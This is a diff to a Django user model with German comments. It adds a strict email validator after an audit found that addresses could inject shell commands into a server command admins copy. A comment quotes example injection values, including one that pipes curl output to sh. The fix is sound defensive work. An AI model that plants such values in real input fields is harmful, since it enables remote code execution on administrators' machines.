@@ -6,7 +6,7 @@ kommen in eigenen Dateien und werden hier importiert.
 """
 
 from django.conf import settings
-from django.core.validators import MaxValueValidator, MinValueValidator
+from django.core.validators import MaxValueValidator, MinValueValidator, RegexValidator
 from django.contrib.auth.models import AbstractBaseUser, BaseUserManager, PermissionsMixin
 from django.db import models
 from django.utils import timezone
@@ -15,6 +15,32 @@ from socos import aktueller_nutzer
 
 
 # --- Nutzer -----------------------------------------------------------------
+
+#: Was als Login-Adresse gilt: Buchstaben, Ziffern und `. _ % + -` vor dem @,
+#: dahinter ein gewöhnlicher Hostname. Das ist **enger** als Djangos
+#: `EmailValidator`, und zwar mit Absicht.
+#:
+#: **Warum:** Die Adresse steht in dem Befehl, den der Admin aus der
+#: Nutzerverwaltung in die Konsole des Servers kopiert (`nutzer_passwort …`,
+#: frontend/src/basis/serverbefehl.ts). RFC-gültig — und für Django in Ordnung —
+#: sind auch `a|curl${IFS}x|sh|b@x.at` und `"$(…)"@x.at`; ein Bearbeiter konnte
+#: sich so eine Adresse selbst ins Profil schreiben (Audit 2026-12). Der Befehl
+#: wird inzwischen gequotet, aber eine Adresse ist auch sonst überall Text, den
+#: jemand weiterreicht — Mailprogramm, Protokoll, Skript. Wer hier arbeitet,
+#: hat eine gewöhnliche Adresse; alles andere ist kein Sonderfall, den man
+#: stützen müsste.
+#:
+#: `\Z` statt `$`: `$` ließe einen Zeilenumbruch am Ende durch.
+#:
+#: Bewusst nicht erlaubt und damit bekannt: quoted-strings (`"a b"@…`) und
+#: Umlaut-Domains — Letztere gingen nur als Punycode (`xn--…`).
+EINFACHE_ADRESSE = RegexValidator(
+    r"\A[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\Z",
+    # Ohne Prozentzeichen im Text: Django setzt die Meldung mit `%` zusammen.
+    "Die Adresse darf nur Buchstaben, Ziffern, Punkt, Unterstrich, Plus und "
+    "Minus enthalten, etwa vorname@sopharmis.com.",
+    code="adresse_zeichen",
+)
 
 
 class NutzerVerwaltung(BaseUserManager):
@@ -30,7 +56,12 @@ class NutzerVerwaltung(BaseUserManager):
         if not email:
             raise ValueError("Ein Konto braucht eine E-Mail-Adresse.")
         felder.setdefault("neuigkeiten_bis", self._neueste_version())
-        nutzer = self.model(email=self.normalize_email(email), name=name, **felder)
+        email = self.normalize_email(email)
+        # Die Prüfung am Feld läuft nur über Formulare und Serializer. Die
+        # Befehle (`nutzer_anlegen`, `daten_einspielen`) kommen hier vorbei —
+        # ohne diese Zeile wäre die Konsole der Weg an der Regel entlang.
+        EINFACHE_ADRESSE(email)
+        nutzer = self.model(email=email, name=name, **felder)
         nutzer.set_unusable_password()
         nutzer.save(using=self._db)
         return nutzer
@@ -56,7 +87,9 @@ class NutzerVerwaltung(BaseUserManager):
         felder.setdefault("is_staff", True)
         felder.setdefault("is_superuser", True)
         felder.setdefault("neuigkeiten_bis", self._neueste_version())
-        nutzer = self.model(email=self.normalize_email(email), name=name, **felder)
+        email = self.normalize_email(email)
+        EINFACHE_ADRESSE(email)
+        nutzer = self.model(email=email, name=name, **felder)
         if password:
             nutzer.set_password(password)
         else:
@@ -75,7 +108,10 @@ class Nutzer(AbstractBaseUser, PermissionsMixin):
     zweiter Mechanismus, den man beim nächsten Mal verwechselt.
     """
 
-    email = models.EmailField("E-Mail", unique=True)
+    # Die Prüfung steht am Feld, damit sie jeden Weg trifft, der über ein
+    # Formular oder einen Serializer schreibt — API (eigenes Profil und Admin)
+    # und Django-Admin. Die Befehle laufen über `NutzerVerwaltung`.
+    email = models.EmailField("E-Mail", unique=True, validators=[EINFACHE_ADRESSE])
     name = models.CharField("Name", max_length=120)
     initialen = models.CharField("Initialen", max_length=4, blank=True)
     farbe = models.CharField("Farbe", max_length=7, default="#BFD9CE")
